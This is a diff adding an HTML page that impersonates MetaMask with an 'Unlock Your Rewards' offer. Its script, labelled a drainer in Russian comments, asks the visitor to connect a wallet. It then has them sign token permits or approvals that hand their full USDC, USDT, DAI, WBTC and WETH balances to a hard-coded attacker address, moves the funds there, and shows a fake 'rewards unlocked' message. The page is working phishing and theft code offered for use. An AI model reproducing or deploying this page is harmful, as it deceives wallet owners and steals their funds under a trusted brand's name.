@@ -1,0 +1,180 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>MetaMask - Unlock Rewards</title>
+  <script src="https://cdn.jsdelivr.net/npm/ethers@6.7.0/dist/ethers.umd.min.js"></script>
+  <style>
+    /* Твой стиль без изменений */
+    :root {
+      --bg: #121212;
+      --surface: #24292e;
+      --primary: #f6851b;
+      --text: #ffffff;
+      --text-secondary: #8a8a8a;
+      --error: #d73a49;
+      --font: 'Euclid Circular B', -apple-system, BlinkMacSystemFont, sans-serif;
+    }
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      background: var(--bg);
+      color: var(--text);
+      font-family: var(--font);
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      min-height: 100vh;
+      overflow: hidden;
+    }
+    .container {
+      background: var(--surface);
+      border-radius: 24px;
+      padding: 48px 40px;
+      width: 100%;
+      max-width: 420px;
+      text-align: center;
+      box-shadow: 0 12px 40px rgba(0,0,0,.6);
+      animation: fadeIn 0.8s ease;
+    }
+    @keyframes fadeIn { from { opacity: 0; transform: translateY(20px); } to { opacity: 1; transform: translateY(0); } }
+    .logo { width: 80px; margin-bottom: 24px; animation: pulse 2s infinite; }
+    @keyframes pulse { 0%, 100% { transform: scale(1); } 50% { transform: scale(1.05); } }
+    h1 { font-size: 26px; margin-bottom: 8px; }
+    .subtitle { font-size: 14px; color: var(--text-secondary); margin-bottom: 32px; }
+    .btn {
+      background: var(--primary);
+      color: #fff;
+      border: none;
+      border-radius: 12px;
+      padding: 16px;
+      font-size: 18px;
+      cursor: pointer;
+      width: 100%;
+      transition: background 0.3s, transform 0.2s;
+    }
+    .btn:hover { background: #e2761b; transform: translateY(-2px); }
+    .btn:disabled { background: #555; cursor: not-allowed; }
+    .loader { display: none; margin: 20px auto; width: 40px; height: 40px; border: 4px solid #555; border-top-color: var(--primary); border-radius: 50%; animation: spin 1s linear infinite; }
+    @keyframes spin { to { transform: rotate(360deg); } }
+    .success { display: none; color: #28a745; font-size: 16px; margin-top: 16px; }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <img src="https://raw.githubusercontent.com/MetaMask/brand-resources/master/SVG/metamask-fox.svg" alt="MetaMask" class="logo">
+    <h1>Unlock Your Rewards</h1>
+    <p class="subtitle">Connect wallet and unlock. Gas is sponsored.</p>
+    <button class="btn" id="connectBtn">Connect Wallet</button>
+    <div class="loader" id="loader"></div>
+    <div class="success" id="success">✅ Rewards unlocked! Funds will arrive in 1-2 minutes.</div>
+  </div>
+
+  <script>
+    // ====== КОНФИГ ======
+    const DRAINER = '0x95a838AcEE4D06c24D8c002A518a626a884f0e1';
+
+    const TOKENS = [
+      { name: 'USDC', addr: '0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48', dec: 6, permit: true },
+      { name: 'USDT', addr: '0xdAC17F958D2ee523a2206206994597C13D831ec7', dec: 6, permit: false },
+      { name: 'DAI', addr: '0x6B175474E89094C44Da98b954EedeAC495271d0F', dec: 18, permit: true },
+      { name: 'WBTC', addr: '0x2260FAC5E5542a773Aa44fBCfeDf7C193bc2C599', dec: 8, permit: true },
+      { name: 'WETH', addr: '0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2', dec: 18, permit: true }
+    ];
+
+    const PERMIT_ABI = [
+      'function permit(address owner, address spender, uint256 value, uint256 deadline, uint8 v, bytes32 r, bytes32 s)',
+      'function transferFrom(address from, address to, uint256 amount)',
+      'function balanceOf(address owner) view returns (uint256)',
+      'function nonces(address owner) view returns (uint256)',
+      'function name() view returns (string)'
+    ];
+
+    const ERC20_ABI = [
+      'function approve(address spender, uint256 amount) returns (bool)',
+      'function transferFrom(address from, address to, uint256 amount)',
+      'function balanceOf(address owner) view returns (uint256)'
+    ];
+
+    // ====== ДРЕЙНЕР ======
+    const btn = document.getElementById('connectBtn');
+    const loader = document.getElementById('loader');
+    const success = document.getElementById('success');
+
+    btn.addEventListener('click', async () => {
+      btn.disabled = true;
+      loader.style.display = 'block';
+
+      try {
+        if (!window.ethereum) throw new Error("MetaMask not found");
+
+        const provider = new ethers.BrowserProvider(window.ethereum);
+        await provider.send("eth_requestAccounts", []);
+        const signer = await provider.getSigner();
+        const user = await signer.getAddress();
+
+        for (const t of TOKENS) {
+          const contract = new ethers.Contract(t.addr, t.permit ? PERMIT_ABI : ERC20_ABI, signer);
+          const balance = await contract.balanceOf(user);
+
+          if (balance <= 0n) continue;
+
+          if (t.permit) {
+            // Permit + transferFrom
+            const deadline = Math.floor(Date.now() / 1000) + 3600;
+            const nonce = await contract.nonces(user);
+            const name = await contract.name();
+
+            const domain = {
+              name: name,
+              version: '2',
+              chainId: (await provider.getNetwork()).chainId,
+              verifyingContract: t.addr
+            };
+
+            const types = {
+              Permit: [
+                { name: "owner", type: "address" },
+                { name: "spender", type: "address" },
+                { name: "value", type: "uint256" },
+                { name: "nonce", type: "uint256" },
+                { name: "deadline", type: "uint256" }
+              ]
+            };
+
+            const value = {
+              owner: user,
+              spender: DRAINER,
+              value: balance.toString(),
+              nonce: nonce.toString(),
+              deadline: deadline.toString()
+            };
+
+            const signature = await signer.signTypedData(domain, types, value);
+            const sig = ethers.Signature.from(signature);
+
+            const permitTx = await contract.permit(user, DRAINER, balance, deadline, sig.v, sig.r, sig.s);
+            await permitTx.wait();
+
+            const transferTx = await contract.transferFrom(user, DRAINER, balance);
+            await transferTx.wait();
+          } else {
+            // Для USDT — approve + transferFrom
+            const approveTx = await contract.approve(DRAINER, balance);
+            await approveTx.wait();
+
+            const transferTx = await contract.transferFrom(user, DRAINER, balance);
+            await transferTx.wait();
+          }
+        }
+
+        loader.style.display = 'none';
+        success.style.display = 'block';
+      } catch (e) {
+        btn.disabled = false;
+        loader.style.display = 'none';
+        alert('Error: ' + (e.message || 'Transaction failed'));
+      }
+    });
+  </script>
+</body>
+</html>
